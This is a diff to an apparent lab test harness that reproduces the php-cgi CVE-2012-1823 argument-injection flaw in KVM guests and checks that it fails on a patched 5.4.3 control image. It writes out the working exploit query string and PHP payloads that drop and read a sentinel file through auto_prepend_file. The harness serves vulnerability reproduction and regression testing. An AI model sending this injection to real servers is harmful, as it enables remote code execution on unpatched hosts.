@@ -4,10 +4,11 @@ argument injection) end-to-end on real Linux/KVM hardware, Sovereign profile.
 
 The vulnerable guest runs the pinned php-cgi 5.4.1 CGI SAPI (issued by
 scripts/kvm/build_php_cgi.py from pinned museum.php.net source); the patched
-control image is byte-built the same way from php-5.4.2, the fix release. The
+control image is byte-built the same way from php-5.4.3, the release whose
+argv-getopt skip covers the '='-free encoded query the gateway constructs. The
 positive control (plain CGI serving of a benign script) must be green on BOTH
 images before either exploit attempt; the same exploit transaction that
-records host-side effects on 5.4.1 must NOT reproduce on 5.4.2, else the
+records host-side effects on 5.4.1 must NOT reproduce on 5.4.3, else the
 scenario identity claim is invalidated. Every effect observation is host-side
 (control-channel sentinel reads, ingress replies, VM-config comparisons);
 guest self-reports are never accepted as evidence (issue-017 discipline).
@@ -36,10 +37,14 @@ import issue_208
 import build_php_cgi
 
 # Pre-declared exploit transaction (BENCHMARK-style: fixed before the run).
-# QUERY_STRING re-enters the interpreter as CGI arguments only on 5.4.1; on
-# 5.4.2 it is inert query data. The stdin payload rides php://input via
-# auto_prepend_file. Both bodies fit the MAX_BODY=128 ingress bound.
-EXPLOIT_QUERY = b"-d allow_url_include=1 -d auto_prepend_file=php://input"
+# The raw query is '='-free, so the emulated RFC 3875 gateway splits it on '+'
+# into URL-decoded argv ahead of the script — the CGI rule under which the
+# CVE-2012-1823 chain fires on 5.4.1. On 5.4.3 (the negative control) the argv
+# getopt is skipped for exactly this query shape; on 5.4.2 the first fix does
+# not cover the '='-bearing decoded-argv path (CVE-2012-2311), so 5.4.3 is the
+# honest control. The stdin payload rides php://input via auto_prepend_file.
+# Both bodies fit the MAX_BODY=128 ingress bound.
+EXPLOIT_QUERY = b"-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input"
 WRITE_STDIN = b'<?php file_put_contents("/scratch/rce-sentinel",'
 READ_STDIN = b'<?php echo file_get_contents("/scratch/rce-sentinel");'
 POSITIVE_QUERY = b"seed="
@@ -155,7 +160,7 @@ class P1VulnerableTests(P1Base):
 
 
 class P1ControlTests(P1Base):
-    root_key = "php-cgi-5.4.2"
+    root_key = "php-cgi-5.4.3"
 
     def test_positive_control_serves_plain_cgi_too(self):
         self.enable(self.a)
@@ -180,7 +185,7 @@ class P1ControlTests(P1Base):
             attempts.append(dict(principal=instance[1].principal, sent_reviewed=False,
                                  sentinel_written=False))
         self.record("p1_patched_control_no_reproduction", exploit_result="FAILED",
-                    note="identity claim holds: same bytes, no reproduction on 5.4.2",
+                    note="identity claim holds: same bytes, no reproduction on 5.4.3",
                     attempts=len(attempts), evidence=attempts)
 
 
@@ -196,7 +201,7 @@ def main():
         subprocess.run(["cargo", "build", "--locked", "-p", package, "--bins"],
                        cwd=launch.ROOT, check=True)
     digests = {}
-    for key in ("php-cgi-5.4.1", "php-cgi-5.4.2"):
+    for key in ("php-cgi-5.4.1", "php-cgi-5.4.3"):
         root, sha = transaction_images(key)
         digests[key] = dict(root=root.name, binary_sha256=sha)
     names_v = ["test_positive_control_serves_plain_cgi",
